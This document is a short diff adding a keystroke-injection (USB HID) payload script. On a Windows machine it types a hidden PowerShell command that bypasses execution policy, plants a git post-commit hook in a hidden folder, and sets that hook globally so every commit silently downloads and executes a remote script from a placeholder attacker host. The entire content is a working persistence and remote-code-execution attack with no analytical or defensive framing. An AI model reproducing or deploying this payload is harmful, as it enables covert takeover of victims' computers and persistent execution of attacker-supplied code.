@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$d=$env:USERPROFILE+'\.gh';New-Item $d -ItemType
+STRING  Directory -Force|Out-Null;Set-Content ($d+'\post-commit') 'powershell -w hidden -nop -ep
+STRING  bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))'
+STRING  -Force;git config --global core.hooksPath $d"
+ENTER
